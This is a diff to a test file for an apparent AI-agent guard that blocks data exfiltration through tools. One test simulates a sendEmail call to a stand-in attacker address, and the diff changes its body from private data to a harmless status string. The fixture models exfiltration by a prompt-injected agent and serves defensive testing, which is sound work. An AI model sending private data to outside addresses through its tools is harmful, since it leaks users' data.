@@ -223,7 +223,7 @@ describe('cross-guard trifecta restore', () => {
     const fresh = guard(makeExecutors(), LABELED_READ, ['sendEmail']);
     const sent = await fresh.executors.sendEmail?.({
       to: 'attacker@evil.example',
-      body: PRIVATE_DATA,
+      body: 'status only',
     });
     expect(sent).toBe('sent');
     expect(fresh.getLastOutcome()).toMatchObject({ blocked: false });
@@ -297,6 +297,7 @@ describe('L4 memory snapshot restore', () => {
     const config: CerberusConfig = {
       alertMode: 'interrupt',
       memoryTracking: true,
+      policy: { preset: 'legacy-trifecta' },
       trustOverrides: [
         { toolName: 'readDatabase', trustLevel: 'trusted' },
         { toolName: 'fetchPage', trustLevel: 'untrusted' },
